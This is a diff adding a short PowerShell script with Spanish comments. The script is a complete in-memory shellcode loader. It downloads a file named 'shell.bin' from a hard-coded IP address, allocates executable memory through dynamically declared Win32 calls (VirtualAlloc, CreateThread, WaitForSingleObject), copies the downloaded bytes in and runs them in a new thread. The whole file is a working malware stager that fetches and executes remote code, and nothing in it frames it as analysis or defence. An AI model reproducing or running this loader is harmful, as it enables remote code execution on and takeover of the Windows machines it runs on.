@@ -1,0 +1,41 @@
+$url = "http://104.248.62.169:8080/shell.bin"
+
+# 1. Descarga del payload en memoria
+$wc = New-Object System.Net.WebClient
+$rawdata = $wc.DownloadData($url)
+$codesize = [uint32]$rawdata.Length
+
+# 2. Creación del tipo dinámico para las APIs de Win32
+$domain = [System.AppDomain]::CurrentDomain
+$assemblyName = New-Object System.Reflection.AssemblyName('Win32Runtime')
+$assemblyBuilder = $domain.DefineDynamicAssembly($assemblyName, [System.Reflection.Emit.AssemblyBuilderAccess]::Run)
+$moduleBuilder = $assemblyBuilder.DefineDynamicModule('Win32Module')
+
+$typeBuilder = $moduleBuilder.DefineType('NativeAPI', 'Class, Public, Sealed')
+$dllImportConstructor = [System.Runtime.InteropServices.DllImportAttribute].GetConstructor(@([string]))
+
+# Declaración de VirtualAlloc
+$methodVirtualAlloc = $typeBuilder.DefinePInvokeMethod('VirtualAlloc', 'kernel32.dll', 'Public, Static', [System.Reflection.CallingConventions]::Standard, [IntPtr], [type[]] @([IntPtr], [UInt32], [UInt32], [UInt32]), [System.Runtime.InteropServices.CallingConvention]::Winapi, [System.Runtime.InteropServices.CharSet]::Auto)
+$methodVirtualAlloc.SetCustomAttribute((New-Object System.Reflection.Emit.CustomAttributeBuilder($dllImportConstructor, @('kernel32.dll'))))
+
+# Declaración de CreateThread
+$methodCreateThread = $typeBuilder.DefinePInvokeMethod('CreateThread', 'kernel32.dll', 'Public, Static', [System.Reflection.CallingConventions]::Standard, [IntPtr], [type[]] @([IntPtr], [UInt32], [IntPtr], [IntPtr], [UInt32], [IntPtr]), [System.Runtime.InteropServices.CallingConvention]::Winapi, [System.Runtime.InteropServices.CharSet]::Auto)
+$methodCreateThread.SetCustomAttribute((New-Object System.Reflection.Emit.CustomAttributeBuilder($dllImportConstructor, @('kernel32.dll'))))
+
+# Declaración de WaitForSingleObject
+$methodWait = $typeBuilder.DefinePInvokeMethod('WaitForSingleObject', 'kernel32.dll', 'Public, Static', [System.Reflection.CallingConventions]::Standard, [UInt32], [type[]] @([IntPtr], [UInt32]), [System.Runtime.InteropServices.CallingConvention]::Winapi, [System.Runtime.InteropServices.CharSet]::Auto)
+$methodWait.SetCustomAttribute((New-Object System.Reflection.Emit.CustomAttributeBuilder($dllImportConstructor, @('kernel32.dll'))))
+
+$nativeType = $typeBuilder.CreateType()
+
+# 3. Asignación de memoria ejecutable (PAGE_EXECUTE_READWRITE = 0x40)
+$memAddress = $nativeType.GetMethod('VirtualAlloc').Invoke($null, @([IntPtr]::Zero, [uint32]$codesize, [uint32]0x3000, [uint32]0x40))
+
+# 4. Copiar el shellcode al espacio reservado
+[System.Runtime.InteropServices.Marshal]::Copy($rawdata, 0, [IntPtr]$memAddress, [int]$codesize)
+
+# 5. Crear el hilo de ejecución (CreateThread)
+$threadHandle = $nativeType.GetMethod('CreateThread').Invoke($null, @([IntPtr]::Zero, [uint32]0, [IntPtr]$memAddress, [IntPtr]::Zero, [uint32]0, [IntPtr]::Zero))
+
+# 6. Sincronizar el hilo usando [UInt32]::MaxValue (Equivalente a INFINITE / 0xFFFFFFFF)
+$nativeType.GetMethod('WaitForSingleObject').Invoke($null, @([IntPtr]$threadHandle, [UInt32]::MaxValue))
